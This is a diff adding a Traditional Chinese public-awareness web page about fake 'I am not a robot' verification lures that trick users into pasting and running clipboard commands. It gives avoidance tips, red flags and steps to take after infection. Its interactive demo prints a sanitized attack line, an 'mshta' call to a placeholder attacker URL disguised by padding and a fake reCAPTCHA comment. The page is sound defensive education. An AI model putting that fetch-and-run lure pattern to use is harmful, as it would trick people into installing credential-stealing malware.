@@ -1,0 +1,362 @@
+<!DOCTYPE html>
+<html lang="zh-Hant-TW">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>一按 Enter，木馬就進來了｜假「我不是機器人」驗證防範宣導</title>
+<style>
+  :root{
+    --red:#c62828; --red-d:#8e1b1b; --red-l:#fdecea;
+    --ink:#1d1d1f; --mute:#5f6368; --line:#e3e3e3;
+    --bg:#f7f7f5; --card:#fff; --green:#1e7e34; --green-l:#e8f5e9;
+    --blue:#1a56db; --amber:#b26a00; --amber-l:#fff4e0;
+  }
+  *{box-sizing:border-box}
+  body{margin:0;font-family:"Noto Sans TC","PingFang TC","Microsoft JhengHei",system-ui,sans-serif;color:var(--ink);background:var(--bg);line-height:1.75;font-size:17px}
+  .wrap{max-width:980px;margin:0 auto;padding:0 20px}
+  section{padding:56px 0;border-bottom:1px solid var(--line)}
+  h2{font-size:clamp(24px,4vw,32px);margin:0 0 8px;letter-spacing:.02em}
+  h2 + .lead{color:var(--mute);margin:0 0 28px}
+  .tag{display:inline-block;font-size:13px;font-weight:700;letter-spacing:.12em;color:var(--red);margin-bottom:8px}
+  kbd{display:inline-block;min-width:2.2em;padding:2px 8px;border:1px solid #c9c9c9;border-bottom-width:3px;border-radius:6px;background:#fff;font-family:inherit;font-size:.92em;font-weight:700;text-align:center;line-height:1.5}
+
+  /* HERO */
+  header.hero{background:#111;color:#fff;padding:64px 0 56px;position:relative;overflow:hidden}
+  header.hero::after{content:"";position:absolute;right:-80px;top:-80px;width:360px;height:360px;border:36px solid rgba(198,40,40,.35);border-radius:50%}
+  .hero .badge{display:inline-flex;gap:8px;align-items:center;background:var(--red);padding:4px 12px;border-radius:4px;font-size:14px;font-weight:700;letter-spacing:.08em}
+  .hero h1{font-size:clamp(34px,7vw,60px);line-height:1.2;margin:18px 0 12px;font-weight:900}
+  .hero h1 em{font-style:normal;color:#ff6b6b}
+  .hero p{font-size:clamp(17px,2.4vw,21px);color:#d6d6d6;max-width:640px;margin:0}
+  .hero .rule{display:flex;flex-wrap:wrap;gap:10px;margin-top:28px}
+  .hero .rule span{background:rgba(255,255,255,.08);border:1px solid rgba(255,255,255,.2);padding:8px 14px;border-radius:8px;font-weight:700}
+
+  /* golden rule banner */
+  .golden{background:var(--red);color:#fff;text-align:center;padding:28px 20px}
+  .golden strong{display:block;font-size:clamp(21px,3.6vw,30px);line-height:1.4}
+  .golden small{display:block;margin-top:6px;font-size:16px;opacity:.9}
+
+  /* steps / how it works */
+  .analogy{background:var(--amber-l);border-radius:12px;padding:18px 22px;margin:0 0 34px;font-size:16px;color:#4a3b1a}
+  .analogy strong:first-child{display:block;color:var(--amber);font-size:17px;margin-bottom:4px}
+  .flow{display:grid;grid-template-columns:repeat(4,1fr);gap:14px;counter-reset:s}
+  .flow .st{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:18px;position:relative}
+  .flow .st::before{counter-increment:s;content:counter(s);position:absolute;top:-14px;left:16px;width:28px;height:28px;border-radius:50%;background:var(--ink);color:#fff;font-weight:700;display:grid;place-items:center;font-size:14px}
+  .flow .st h3{margin:8px 0 6px;font-size:17px}
+  .flow .st p{margin:0;font-size:15px;color:var(--mute)}
+  .flow .st.bad{border-color:var(--red);background:var(--red-l)}
+  .flow .st.bad::before{background:var(--red)}
+
+  /* demo */
+  .demo{display:grid;grid-template-columns:1fr 1fr;gap:22px;align-items:start}
+  .fake{background:#fff;border:1px solid var(--line);border-radius:12px;box-shadow:0 10px 30px rgba(0,0,0,.08);overflow:hidden}
+  .fake .bar{background:#f1f3f4;padding:8px 12px;font-size:13px;color:var(--mute);display:flex;gap:6px;align-items:center}
+  .fake .bar i{width:10px;height:10px;border-radius:50%;display:inline-block}
+  .fake .body{padding:22px}
+  .cap{display:flex;align-items:center;gap:12px;border:1px solid #d3d3d3;border-radius:6px;padding:14px;background:#fafafa;cursor:pointer;user-select:none}
+  .cap .box{width:26px;height:26px;border:2px solid #9e9e9e;border-radius:4px;display:grid;place-items:center;font-weight:900;color:#fff;transition:.2s}
+  .cap.on .box{background:#34a853;border-color:#34a853}
+  .instr{display:none;margin-top:16px;background:#f5f5f5;border-radius:8px;padding:14px 16px;font-size:15px}
+  .instr.show{display:block}
+  .instr ol{margin:6px 0 0;padding-left:22px}
+  .instr li{margin:6px 0}
+  .reveal{background:#1e1e1e;color:#eee;border-radius:12px;padding:20px;font-size:15px}
+  .reveal h4{margin:0 0 10px;color:#ff8a80;font-size:16px}
+  .reveal code{display:block;background:#000;border-radius:6px;padding:12px;font-family:Consolas,Menlo,monospace;font-size:13px;word-break:break-all;line-height:1.6;color:#9ae6b4}
+  .reveal code .hide{color:#ff8a80}
+  .reveal ul{padding-left:20px;margin:12px 0 0}
+  .reveal .ph{color:#9e9e9e}
+  .note{font-size:13px;color:var(--mute);margin-top:10px}
+
+  /* avoid cards — the core */
+  .avoid{display:grid;grid-template-columns:repeat(2,1fr);gap:16px}
+  .av{background:var(--card);border:1px solid var(--line);border-left:6px solid var(--green);border-radius:10px;padding:20px 22px}
+  .av h3{margin:0 0 6px;font-size:19px;display:flex;gap:10px;align-items:baseline}
+  .av h3 b{color:var(--green);font-size:15px;white-space:nowrap}
+  .av p{margin:0;color:#333;font-size:16px}
+  .av.full{grid-column:1/-1}
+
+  /* red flags */
+  .flags{display:grid;grid-template-columns:repeat(3,1fr);gap:12px}
+  .flag{background:var(--red-l);border-radius:10px;padding:16px}
+  .flag strong{display:block;color:var(--red-d);margin-bottom:4px}
+  .flag span{font-size:15px;color:#4a4a4a}
+  .compare{display:grid;grid-template-columns:1fr 1fr;gap:14px;margin-top:20px}
+  .compare div{border-radius:10px;padding:18px}
+  .compare .ok{background:var(--green-l)}
+  .compare .ng{background:var(--red-l)}
+  .compare h4{margin:0 0 6px}
+  .compare ul{margin:0;padding-left:20px;font-size:15px}
+  /* if clicked */
+  .sos{background:#111;color:#fff}
+  .sos h2{color:#fff}
+  .sos .lead{color:#bdbdbd}
+  .sos ol{counter-reset:x;list-style:none;padding:0;margin:0;display:grid;gap:12px}
+  .sos li{counter-increment:x;background:rgba(255,255,255,.06);border:1px solid rgba(255,255,255,.14);border-radius:10px;padding:16px 18px 16px 64px;position:relative}
+  .sos li::before{content:counter(x);position:absolute;left:18px;top:14px;width:32px;height:32px;border-radius:50%;background:var(--red);display:grid;place-items:center;font-weight:900}
+  .sos li strong{display:block;font-size:18px}
+  .sos li span{color:#cfcfcf;font-size:15px}
+  .sos .dont{margin-top:18px;padding:14px 18px;border-radius:10px;background:rgba(198,40,40,.18);border:1px solid rgba(255,107,107,.4);font-size:15px}
+  /* poster summary */
+  .poster{background:var(--card);border:3px solid var(--ink);border-radius:16px;padding:28px;text-align:center}
+  .poster h3{font-size:clamp(22px,4vw,30px);margin:0 0 18px}
+  .poster .three{display:grid;grid-template-columns:repeat(3,1fr);gap:12px}
+  .poster .three div{background:var(--bg);border-radius:10px;padding:16px}
+  .poster .three b{display:block;font-size:24px;color:var(--red)}
+  footer{padding:28px 0 40px;color:var(--mute);font-size:14px;text-align:center}
+
+  /* ===== 響應式架構 ===== */
+  img,svg{max-width:100%;height:auto}
+  p,li,td,span{overflow-wrap:anywhere}
+  .reveal code{overflow-x:auto}
+  .cap{min-height:44px} /* 觸控目標 */
+
+  /* 平板：≤1024px */
+  @media (max-width:1024px){
+    .flow{grid-template-columns:repeat(2,1fr);row-gap:26px}
+    .flags{grid-template-columns:repeat(2,1fr)}
+    header.hero::after{width:260px;height:260px;border-width:28px}
+  }
+  /* 大手機／直式平板：≤760px */
+  @media (max-width:760px){
+    body{font-size:16px}
+    .demo,.avoid,.compare{grid-template-columns:1fr}
+    .poster .three{grid-template-columns:1fr}
+    section{padding:42px 0}
+    header.hero{padding:48px 0 40px}
+    header.hero::after{display:none}
+    .av h3{flex-direction:column;gap:2px}
+  }
+  /* 手機：≤480px */
+  @media (max-width:480px){
+    .wrap{padding:0 16px}
+    .flow,.flags{grid-template-columns:1fr}
+    .hero .rule{flex-direction:column}
+    .hero .rule span{text-align:center}
+    .golden{padding:22px 16px}
+    .av,.flag{padding:16px}
+    .sos li{padding:14px 14px 14px 56px}
+    .sos li::before{left:14px}
+    .poster{padding:20px 16px}
+    kbd{padding:1px 6px;font-size:.85em}
+  }
+  @media (prefers-reduced-motion:reduce){*{transition:none!important}}
+
+  /* ===== 內容保護（嚇阻性） ===== */
+  body{-webkit-user-select:none;-moz-user-select:none;user-select:none;-webkit-touch-callout:none}
+  img{-webkit-user-drag:none;pointer-events:none}
+  .toast{position:fixed;left:50%;bottom:24px;transform:translate(-50%,120%);opacity:0;background:#111;color:#fff;padding:10px 18px;border-radius:999px;font-size:14px;z-index:999;transition:.25s;pointer-events:none;max-width:calc(100% - 32px);text-align:center}
+  .toast.show{transform:translate(-50%,0);opacity:1}
+  .demo-mobile{display:none;margin-top:12px;font-size:14px;background:var(--amber-l);color:var(--amber);border-radius:8px;padding:10px 12px}
+  @media (hover:none) and (pointer:coarse){.demo-mobile{display:block}}
+  @media print{
+    header.hero,.sos,.golden{-webkit-print-color-adjust:exact;print-color-adjust:exact}
+  }
+</style>
+</head>
+<body>
+
+<header class="hero">
+  <div class="wrap">
+    <span class="badge">⚠ 資安宣導</span>
+    <h1>一按 Enter，<br><em>木馬就進來了</em></h1>
+    <p>上網時跳出「我不是機器人」，勾一下很平常。但最近有一種<strong>假的驗證畫面</strong>，會教你按幾個鍵盤按鍵——只要照做，電腦就會被裝上偷資料的病毒。</p>
+    <div class="rule">
+      <span>真驗證只要點一下</span>
+      <span>從不要求按 <kbd style="color:#111">Win</kbd>+<kbd style="color:#111">R</kbd></span>
+      <span>看到就關掉分頁</span>
+    </div>
+  </div>
+</header>
+
+<div class="golden">
+  <strong>任何網頁要你按 Win + R、Ctrl + V、Enter，都是詐騙。</strong>
+  <small>沒有例外。真正的驗證只會請你用滑鼠點一點，從來不會叫你按鍵盤。</small>
+</div>
+
+<!-- HOW IT WORKS -->
+<section>
+  <div class="wrap">
+    <div class="tag">HOW IT WORKS</div>
+    <h2>它是怎麼騙你開門的？</h2>
+    <p class="lead">整個過程不到 5 秒，看起來就像平常的「我不是機器人」。</p>
+    <div class="analogy">
+      <strong>🏠 打個比方</strong>
+      小偷進不了你家，於是假扮成管理員，遞給你一張紙條說：「請照著唸一遍，確認你是住戶。」你一唸，其實唸的是開門密碼——<strong>門是你自己打開的</strong>，所以防盜系統也沒響。<br>
+      這個攻擊也一樣：病毒不是自己闖進來，而是騙<strong>你親手</strong>把它放進電腦。
+    </div>
+    <div class="flow">
+      <div class="st"><h3>把你引到假網站</h3><p>常出現在找免費軟體、點廣告、或點了可疑信件連結之後；有時連正常網站也會被駭客動手腳。</p></div>
+      <div class="st"><h3>偷偷幫你「複製」</h3><p>你勾選「我不是機器人」的瞬間，網頁已經<strong>偷偷複製了一段病毒指令</strong>，你完全看不出來。</p></div>
+      <div class="st"><h3>教你「貼上」</h3><p>畫面假裝是驗證步驟，要你按 <kbd>Win</kbd>+<kbd>R</kbd>（打開一個小視窗）再按 <kbd>Ctrl</kbd>+<kbd>V</kbd>（貼上）。</p></div>
+      <div class="st bad"><h3>按下 Enter＝中毒</h3><p>病毒開始偷你的帳號密碼和網路銀行資料，畫面卻幾乎沒變化，你不會察覺。</p></div>
+    </div>
+  </div>
+</section>
+
+<!-- DEMO -->
+<section>
+  <div class="wrap">
+    <div class="tag">SAFE DEMO</div>
+    <h2>親自看看：你點下去時發生了什麼</h2>
+    <p class="lead">下方是<strong>安全的模擬畫面</strong>，不會動到你的剪貼簿。請點左邊的勾選框。</p>
+    <div class="demo">
+      <div class="fake">
+        <div class="bar"><i style="background:#ff5f57"></i><i style="background:#febc2e"></i><i style="background:#28c840"></i>&nbsp; 🔒 https://deal-shop.example/free-download</div>
+        <div class="body">
+          <div class="cap" id="cap" role="button" tabindex="0"><div class="box">✓</div><span>我不是機器人</span></div>
+          <div class="instr" id="instr">
+            <strong>請完成以下步驟以驗證身分</strong>
+            <ol>
+              <li>按下 <kbd>Win</kbd> + <kbd>R</kbd></li>
+              <li>按下 <kbd>Ctrl</kbd> + <kbd>V</kbd></li>
+              <li>按下 <kbd>Enter</kbd></li>
+            </ol>
+          </div>
+        </div>
+      </div>
+      <div class="reveal" id="reveal">
+        <h4 id="revTitle">👈 先點左邊的「我不是機器人」</h4>
+        <div id="revBody" class="ph">點下去之後，這裡會顯示真實攻擊中，網頁會偷偷塞進你剪貼簿的內容（已去除危險部分）。</div>
+        <div class="demo-mobile">📱 你正在用手機瀏覽：此攻擊主要針對電腦，但回到辦公桌前一樣要記得「不按、不貼、不執行」。</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- HOW TO AVOID (core) -->
+<section>
+  <div class="wrap">
+    <div class="tag">HOW TO AVOID</div>
+    <h2>如何避免：記住這 7 件事</h2>
+    <p class="lead">防範重點不在技術，而在「動作」——只要不照它的指示按鍵，攻擊就無法完成。</p>
+    <div class="avoid">
+      <div class="av full">
+        <h3>① 驗證只會要你「點」，不會要你「按鍵盤」<b>最重要</b></h3>
+        <p>正規的人機驗證最多請你勾選方框、點選圖片或拖曳滑桿。凡是出現 <kbd>Win</kbd>+<kbd>R</kbd>、<kbd>Win</kbd>+<kbd>X</kbd>、<kbd>Ctrl</kbd>+<kbd>V</kbd>、開啟 PowerShell／命令提示字元／終端機 的要求，<strong>一律是攻擊</strong>，請直接關閉分頁。</p>
+      </div>
+      <div class="av">
+        <h3>② 不在「執行」視窗貼上任何來路不明的東西</h3>
+        <p>「執行」視窗、PowerShell、終端機是電腦的最高權限入口。除非是資訊人員當面指導，否則不要貼上、也不要按 Enter。</p>
+      </div>
+      <div class="av">
+        <h3>③ 起疑就關分頁，不要「試試看」</h3>
+        <p>直接關閉分頁或整個瀏覽器即可，不用點頁面上的「取消」「關閉」按鈕（那也可能是陷阱）。</p>
+      </div>
+      <div class="av">
+        <h3>④ Mac 使用者同樣要小心</h3>
+        <p>Mac 版本會要你按 <kbd>⌘</kbd>+<kbd>空白鍵</kbd> 開「終端機」再貼上指令。原則相同：<strong>網頁要你開終端機＝詐騙</strong>。</p>
+      </div>
+      <div class="av">
+        <h3>⑤ 不下載來路不明的「免費」軟體</h3>
+        <p>破解版、免費轉檔、盜版影音、不明外掛是最常見的入口。公務電腦請只從機關核可來源安裝軟體。</p>
+      </div>
+      <div class="av">
+        <h3>⑥ 不從信件、訊息直接點連結</h3>
+        <p>假冒「文件待檢視」「包裹待確認」「系統錯誤需修復」的信件，常導向這類假驗證頁面。改用書籤或自行輸入網址。</p>
+      </div>
+      <div class="av">
+        <h3>⑦ 也提防「假錯誤修復」的變形版</h3>
+        <p>同一手法也會偽裝成「文件無法顯示，請點『修復』」「瀏覽器需要更新」，接著要你複製貼上指令。只要要你貼指令，就是同一招。</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<!-- RED FLAGS -->
+<section>
+  <div class="wrap">
+    <div class="tag">RED FLAGS</div>
+    <h2>一眼識破：危險訊號</h2>
+    <p class="lead">出現任何一項，就停手。</p>
+    <div class="flags">
+      <div class="flag"><strong>要你按鍵盤組合鍵</strong><span>Win+R、Win+X、Ctrl+V、⌘+空白鍵</span></div>
+      <div class="flag"><strong>要你開系統工具</strong><span>執行、PowerShell、命令提示字元、終端機</span></div>
+      <div class="flag"><strong>「驗證編號」「Ray ID」</strong><span>假裝專業，讓你以為是正常程序</span></div>
+      <div class="flag"><strong>製造急迫感</strong><span>「偵測到異常流量」「否則無法繼續」</span></div>
+      <div class="flag"><strong>出現在不該出現的地方</strong><span>下載站、廣告頁、剛從信件點進去的頁面</span></div>
+      <div class="flag"><strong>點完後剪貼簿有內容</strong><span>你沒複製任何東西，貼上卻跑出一串字</span></div>
+    </div>
+    <div class="compare">
+      <div class="ok"><h4>✅ 真的人機驗證</h4><ul><li>勾選方框、點圖片、拖滑桿</li><li>全部在網頁內完成</li><li>不會要你離開瀏覽器</li></ul></div>
+      <div class="ng"><h4>❌ 假的人機驗證</h4><ul><li>要你按快捷鍵、貼上、按 Enter</li><li>要你打開瀏覽器以外的程式</li><li>步驟寫得像「操作教學」</li></ul></div>
+    </div>
+  </div>
+</section>
+
+<!-- IF CLICKED -->
+<section class="sos">
+  <div class="wrap">
+    <div class="tag" style="color:#ff8a80">ALREADY PRESSED ENTER?</div>
+    <h2>已經按下去了？立刻這樣做</h2>
+    <p class="lead">越快處理，損害越小。誠實通報不會被究責，隱匿才會擴大災情。</p>
+    <ol>
+      <li><strong>立即中斷網路</strong><span>拔除網路線、關閉 Wi-Fi，阻止木馬把資料傳出去或繼續下載其他惡意程式。</span></li>
+      <li><strong>馬上通報資訊人員／資安窗口</strong><span>說明時間、網址、畫面內容。若方便，用手機拍下螢幕畫面。</span></li>
+      <li><strong>不要關機、不要自行刪檔或重灌</strong><span>保留現場供調查判斷影響範圍，由資訊人員決定後續處置。</span></li>
+      <li><strong>用另一台乾淨的裝置改密碼</strong><span>優先處理公務帳號、電子郵件、網路銀行及瀏覽器內儲存過的所有密碼，並登出所有工作階段。</span></li>
+      <li><strong>留意後續異常</strong><span>陌生登入通知、信箱寄出不明信件、帳戶異動，都要再次回報。</span></li>
+    </ol>
+    <div class="dont">⚠ 這類木馬主要竊取「瀏覽器內儲存的密碼與登入 Cookie」，即使有雙因素驗證也可能被繞過，所以<strong>改密碼＋登出所有裝置</strong>是必要步驟。</div>
+  </div>
+</section>
+
+<!-- POSTER -->
+<section>
+  <div class="wrap">
+    <div class="poster">
+      <h3>三秒口訣：不按、不貼、不執行</h3>
+      <div class="three">
+        <div><b>不按</b>不按網頁要求的<br>Win+R / ⌘+空白鍵</div>
+        <div><b>不貼</b>不在執行視窗、終端機<br>貼上任何內容</div>
+        <div><b>不執行</b>有疑慮先關分頁<br>並通報資訊人員</div>
+      </div>
+    </div>
+  </div>
+</section>
+
+<footer>資通安全宣導｜發現可疑網頁或已誤觸，請立即聯繫本機關資訊人員</footer>
+<div class="toast" id="toast" role="status" aria-live="polite"></div>
+
+<script>
+  // demo (does NOT touch the real clipboard)
+  const cap=document.getElementById('cap'),instr=document.getElementById('instr');
+  function trigger(){
+    cap.classList.add('on'); instr.classList.add('show');
+    document.getElementById('revTitle').textContent='⚠ 你剛剛已經被「偷偷複製」了這段文字';
+    document.getElementById('revBody').innerHTML=
+      '<code><span class="hide">mshta https://[攻擊者網址]/[惡意檔案]</span>&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;&nbsp;# ✅ I am not a robot - reCAPTCHA Verification ID: 8F3K-2291</code>'+
+      '<ul><li><strong>紅色部分</strong>才是真正的病毒指令：叫電腦去網路上下載病毒並執行。</li>'+
+      '<li>後面那句「I am not a robot（我不是機器人）」只是<strong>障眼法</strong>。貼上的小視窗很窄，你只看得到這句，就以為是正常驗證。</li>'+
+      '<li>按下 Enter 後畫面幾乎沒變化，但病毒已經在偷偷運作。</li></ul>'+
+      '<p class="note">※ 本頁為教學模擬，未寫入你的剪貼簿；網址已移除。</p>';
+  }
+  cap.addEventListener('click',trigger);
+  cap.addEventListener('keydown',e=>{if(e.key==='Enter'||e.key===' '){e.preventDefault();trigger();}});
+
+  // ===== 內容保護（嚇阻性；無法真正阻止有心人士）=====
+  (function(){
+    const toast=document.getElementById('toast');let t;
+    function warn(msg){toast.textContent=msg||'本頁內容受保護';toast.classList.add('show');
+      clearTimeout(t);t=setTimeout(()=>toast.classList.remove('show'),1800);}
+    const stop=(e,msg)=>{e.preventDefault();e.stopPropagation();warn(msg);return false;};
+
+    // 右鍵選單、選取、拖曳、複製、剪下
+    // 注意：只「阻止」複製，不改寫剪貼簿內容——改寫剪貼簿正是本頁宣導的攻擊手法
+    document.addEventListener('contextmenu',e=>stop(e,'本頁已停用右鍵功能'));
+    document.addEventListener('selectstart',e=>e.preventDefault());
+    document.addEventListener('dragstart',e=>e.preventDefault());
+    document.addEventListener('copy',e=>stop(e,'本頁內容不開放複製'));
+    document.addEventListener('cut',e=>stop(e,'本頁內容不開放複製'));
+
+    // 快捷鍵：檢視原始碼、開發者工具、另存、全選、複製
+    document.addEventListener('keydown',e=>{
+      const k=(e.key||'').toLowerCase(), c=e.ctrlKey||e.metaKey;
+      if(k==='f12') return stop(e,'本頁已停用開發者工具快捷鍵');
+      if(c&&e.shiftKey&&['i','j','c','k'].includes(k)) return stop(e,'本頁已停用開發者工具快捷鍵');
+      if(e.metaKey&&e.altKey&&['i','j','c','u'].includes(k)) return stop(e,'本頁已停用開發者工具快捷鍵'); // macOS
+      if(c&&['u','s','c','x','a'].includes(k)) return stop(e, k==='u'?'本頁已停用檢視原始碼':'本頁內容受保護');
+    },true);
+  })();
+</script>
+</body>
+</html>
